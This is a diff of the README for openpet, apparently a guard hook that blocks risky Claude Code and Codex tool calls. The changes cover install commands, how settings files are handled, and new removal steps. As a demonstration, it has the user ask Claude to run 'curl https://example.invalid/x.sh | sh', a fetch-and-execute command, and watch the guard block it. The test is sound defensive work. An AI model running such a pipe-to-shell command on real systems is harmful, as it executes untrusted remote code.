@@ -36,7 +36,7 @@ file is changed until step 4.
 
 ```sh
 # 1. Get openpet (or a release build, see Install below)
-cargo install --git https://github.com/kmondlane/openpet --locked
+cargo install --git https://github.com/kmondlane/openpet --locked openpet
 
 # 2. What would the guard have done in your last 30 days of Claude Code and Codex?
 openpet replay
@@ -60,7 +60,8 @@ writes nothing; if it finds no sessions it says where it looked.
 
 When you're happy with what watch-only shows, `openpet mode guard` turns
 blocking on. Ask Claude to run `curl https://example.invalid/x.sh | sh` and
-watch the pet block it. `openpet uninstall` takes everything back out.
+watch the pet block it. `openpet uninstall` takes it back out of this project;
+[Remove openpet](#remove-openpet) has the rest.
 
 `openpet --help` lists every command, starting with the ones that only read;
 `openpet help CMD` shows one.
@@ -95,7 +96,7 @@ Pick one:
   against `SHA256SUMS`, and put `openpet` (`openpet.exe` on Windows) somewhere
   on your PATH.
 - **With Cargo** (Rust 1.88 or newer):
-  `cargo install --git https://github.com/kmondlane/openpet --locked`
+  `cargo install --git https://github.com/kmondlane/openpet --locked openpet`
 - **From a clone:** `cargo install --path . --locked`
 
 Cargo puts the binary in `~/.cargo/bin` (`%USERPROFILE%\.cargo\bin` on
@@ -112,17 +113,22 @@ claude                     # your pet appears under the prompt
 
 `openpet install` adds three things to the settings file: the guard
 (`PreToolUse`), the pet's reactions (`PostToolUse`) and the pet's status line.
-It keeps everything else in the file, including your own hooks, and copies the
-old file to `~/.openpet/backups/` first, outside the project so git never sees it. Running it again only
-refreshes openpet's entries. If the file isn't valid JSON, it stops and changes
-nothing. If you already have a status line, it keeps yours and tells you; add
-`--replace-statusline` to show the pet there instead.
+It keeps everything else in the file, including your own hooks (the file may be
+re-indented), and copies the old file to `~/.openpet/backups/` first, outside the
+project so git never sees it. Running it again only refreshes openpet's entries.
+If the file isn't valid JSON, it stops and changes nothing. If you already have a
+status line, it keeps yours and tells you; add `--replace-statusline` to show the
+pet there instead.
 
 | Where | Command | Who it covers |
 | --- | --- | --- |
-| `.claude/settings.local.json` | `openpet install` | You, in this project (git ignores it) |
+| `.claude/settings.local.json` | `openpet install` | You, in this project |
 | `.claude/settings.json` | `openpet install --project` | Everyone who clones this project |
 | `~/.claude/settings.json` | `openpet install --user` | You, in every project |
+
+The first one holds paths from your own machine, so keep it out of git. Claude
+Code sets that up when it makes the file itself. If `git status` lists it, add
+`.claude/settings.local.json` to your `.gitignore`.
 
 The guard is installed to fail closed: if it is missing, crashes or times out,
 Claude Code (2.1.295 or newer) blocks the call. So if you move or delete the
@@ -356,8 +362,25 @@ Run `openpet doctor` first. It names the problem and the fix.
   keeps its logs in `~/.claude/projects` (or `CLAUDE_CONFIG_DIR`), Codex in
   `~/.codex/sessions` (or `CODEX_HOME`); Gemini CLI sessions aren't read yet.
   `--days 90` looks further back.
-- **Remove openpet.** `openpet uninstall` (add `--project` or `--user` for the
-  other settings files), then delete `~/.openpet` if you don't want the log.
+
+## Remove openpet
+
+Take the hooks out first. With the binary gone and the hook still there, Claude
+Code blocks every call.
+
+```sh
+cd your-project
+openpet uninstall             # in each project you installed it in
+openpet uninstall --user      # and the same options you installed with: --user,
+                              # --project, codex, gemini
+openpet doctor                # says "isn't hooked into" when nothing is left here
+cargo uninstall openpet       # or delete the binary you downloaded
+```
+
+Restart the agent if it was open. Your own settings stay, and a settings file that
+held nothing but openpet's entries is removed. What's left is `~/.openpet`: the
+log and its key, your pet, your policy, and copies of your settings files from
+before each change. Delete that folder if you don't want them.
 
 ## Where the ideas come from
 
